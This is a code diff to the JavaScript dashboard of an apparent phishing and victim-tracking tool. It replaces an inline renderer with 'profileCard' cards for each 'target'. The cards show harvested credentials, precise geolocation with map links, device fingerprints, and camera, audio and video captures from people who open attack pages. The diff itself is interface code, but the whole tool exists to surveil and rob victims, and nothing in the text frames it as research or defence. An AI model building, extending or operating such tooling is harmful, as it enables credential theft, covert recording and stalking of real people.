@@ -96,7 +96,9 @@
     cursors[a.name] = 0;
     feedState[a.name] = { participants: {}, order: [] };
     document.getElementById("feed").innerHTML = "";
+    delete lastProfiles[a.name];
     pollEvents(true);
+    renderProfiles(a.name);
   }
 
   function toolSummary(c) {
@@ -132,6 +134,7 @@
         feedState[name] = { participants: {}, order: [] };
         var f = document.getElementById("feed"); if (f) f.innerHTML = "";
         var p = document.getElementById("parts"); if (p) p.innerHTML = '<span class="muted">No captures yet.</span>';
+        delete lastProfiles[name];
         refresh(true);
         toast("captures cleared");
       });
@@ -163,10 +166,6 @@
       feed.insertAdjacentHTML("beforeend", feedLine(ev));
       feed.scrollTop = feed.scrollHeight;
     }
-    var st = feedState[name] || (feedState[name] = { participants: {}, order: [] });
-    if (!st.participants[ev.sid]) { st.participants[ev.sid] = []; st.order.push(ev.sid); }
-    st.participants[ev.sid].push(ev);
-    renderParts(st);
   }
 
   function feedLine(ev) {
@@ -198,38 +197,84 @@
     }
   }
 
-  function renderParts(st) {
-    var box = document.getElementById("parts");
-    if (!box) return;
-    if (!st.order.length) { box.innerHTML = '<span class="muted">No captures yet.</span>'; return; }
-    box.innerHTML = st.order.map(function (sid) {
-      var evs = st.participants[sid], device = {}, geo = null, creds = [], ip = "",
-          shots = { camera: [], audio: [], video: [] }, aname = currentAttack().name;
-      evs.forEach(function (ev) {
-        if (ev.client_ip) ip = ev.client_ip;
-        if (ev.kind === "device") device = ev.data || {};
-        else if (ev.kind === "geo") geo = ev;
-        else if (ev.kind === "credentials") creds.push((ev.data || {}).fields || {});
-        else if (shots[ev.kind] && ev.media_file) shots[ev.kind].push(ev);
+  var lastProfiles = {};   // name -> JSON string, to avoid re-render flicker
+  function renderProfiles(name) {
+    if (!name) return;
+    j("/api/attacks/" + encodeURIComponent(name) + "/profiles").then(function (data) {
+      if (selected !== name) return;
+      var box = document.getElementById("parts");
+      if (!box) return;
+      var profs = (data && data.profiles) || [];
+      var sig = JSON.stringify(profs);
+      if (lastProfiles[name] === sig) return;   // nothing changed, keep toggle state
+      lastProfiles[name] = sig;
+      if (!profs.length) { box.innerHTML = '<span class="muted">No captures yet.</span>'; return; }
+      box.innerHTML = profs.map(function (p) { return profileCard(name, p); }).join("");
+      box.querySelectorAll(".rawtog").forEach(function (b) {
+        b.onclick = function () {
+          var pre = b.nextElementSibling;
+          var open = pre.style.display !== "none";
+          pre.style.display = open ? "none" : "block";
+          b.textContent = open ? "show raw" : "hide raw";
+        };
       });
-      var geoTxt = !geo ? "not requested" : geo.status === "ok"
-        ? geo.data.latitude + ", " + geo.data.longitude + " (±" + geo.data.accuracy_m + "m)"
-        : geo.status + (geo.data.reason ? " (" + geo.data.reason + ")" : "");
-      var media = "";
-      shots.camera.forEach(function (ev) { media += '<img src="/pslip/media/' + encodeURIComponent(aname) + "/" + esc(ev.media_file) + '">'; });
-      shots.audio.forEach(function (ev) { media += '<audio controls src="/pslip/media/' + encodeURIComponent(aname) + "/" + esc(ev.media_file) + '"></audio>'; });
-      shots.video.forEach(function (ev) { media += '<video controls src="/pslip/media/' + encodeURIComponent(aname) + "/" + esc(ev.media_file) + '"></video>'; });
-      var credsHtml = creds.length ? '<ul class="creds">' + creds.map(function (f) {
-        return "<li>" + esc(Object.keys(f).map(function (k) { return k + "=" + f[k]; }).join("  ")) + "</li>";
-      }).join("") + "</ul>" : '<span class="muted">none</span>';
-      return '<div class="part"><h3>target <code>' + esc(sid.slice(0, 8)) + "</code></h3>" +
-        '<div class="kv"><span class="k">IP</span><span>' + esc(ip || "unavailable") + "</span>" +
-        '<span class="k">Platform</span><span>' + esc(device.platform || "unavailable") + "</span>" +
-        '<span class="k">Timezone</span><span>' + esc(device.timezone || "unavailable") + "</span>" +
-        '<span class="k">Geo</span><span>' + esc(geoTxt) + "</span>" +
-        '<span class="k">Creds</span><span>' + credsHtml + "</span></div>" +
-        (media ? '<div class="shots">' + media + "</div>" : "");
+    }).catch(function () {});
+  }
+
+  function nv(name, ver) { return name ? esc(name) + (ver ? " " + esc(ver) : "") : ""; }
+  function geoText(g) {
+    if (!g) return "";
+    if (g.status !== "ok")
+      return '<span class="muted">' + esc(g.status) + (g.reason ? " (" + esc(g.reason) + ")" : "") + "</span>";
+    var t = esc(g.latitude) + ", " + esc(g.longitude) + (g.accuracy_m != null ? " (\u00b1" + esc(g.accuracy_m) + "m)" : "");
+    if (g.map_url) t += ' <a href="' + esc(g.map_url) + '" target="_blank" rel="noopener">map</a>';
+    return t;
+  }
+  function credsText(list) {
+    if (!list || !list.length) return "";
+    return '<span class="creds-inline">' + list.map(function (f) {
+      return esc(Object.keys(f).map(function (k) { return k + "=" + f[k]; }).join("  "));
+    }).join("<br>") + "</span>";
+  }
+  function mediaBlock(name, events) {
+    var html = "";
+    (events || []).forEach(function (ev) {
+      if (!ev.media_file) return;
+      var src = "/pslip/media/" + encodeURIComponent(name) + "/" + esc(ev.media_file);
+      if (ev.kind === "camera") html += '<img src="' + src + '">';
+      else if (ev.kind === "audio") html += '<audio controls src="' + src + '"></audio>';
+      else if (ev.kind === "video") html += '<video controls src="' + src + '"></video>';
+    });
+    return html ? '<div class="shots">' + html + "</div>" : "";
+  }
+  function profileCard(name, p) {
+    var e = p.enriched || {};
+    var cpuram = (e.cpu_cores != null ? e.cpu_cores + " cores" : "") +
+      (e.memory_gb != null ? (e.cpu_cores != null ? " / " : "") + e.memory_gb + " GB" : "");
+    var rows = [
+      ["IP", esc(p.ip || "unavailable") + (e.ip && e.ip.scope && e.ip.scope !== "unknown"
+        ? ' <span class="muted">(' + esc(e.ip.scope) + ")</span>" : "")],
+      ["Browser", nv(e.browser, e.browser_version)],
+      ["OS", nv(e.os, e.os_version)],
+      ["Device", esc(e.device_type || "")],
+      ["Platform", esc(e.platform || "")],
+      ["Timezone", esc(e.timezone || "")],
+      ["Languages", esc((e.languages || []).join(", "))],
+      ["CPU / RAM", esc(cpuram)],
+      ["Screen", esc(e.screen || "")],
+      ["Network", esc(e.connection || "")],
+      ["Geo", geoText(p.geo)],
+      ["Creds", credsText(p.credentials)],
+    ];
+    var kv = rows.filter(function (r) { return r[1]; }).map(function (r) {
+      return '<span class="k">' + r[0] + "</span><span>" + r[1] + "</span>";
     }).join("");
+    var raw = esc(JSON.stringify(p.events, null, 2));
+    return '<div class="part"><h3>target <code>' + esc(p.sid.slice(0, 8)) + "</code>" +
+      (e.summary ? '<span class="dossum">' + esc(e.summary) + "</span>" : "") + "</h3>" +
+      '<div class="kv">' + kv + "</div>" +
+      mediaBlock(name, p.events) +
+      '<button class="rawtog">show raw</button><pre class="raw" style="display:none">' + raw + "</pre></div>";
   }
 
   /* ---- create form ---- */
@@ -355,6 +400,9 @@
   j("/api/templates").then(function (t) { templatesCache = t; }).finally(function () {
     refresh(true);
     checkUpdate();
-    setInterval(function () { refresh(false); pollEvents(); }, 1500);
+    setInterval(function () {
+      refresh(false); pollEvents();
+      if (selected && selected !== "__new__") renderProfiles(selected);
+    }, 1500);
   });
 })();
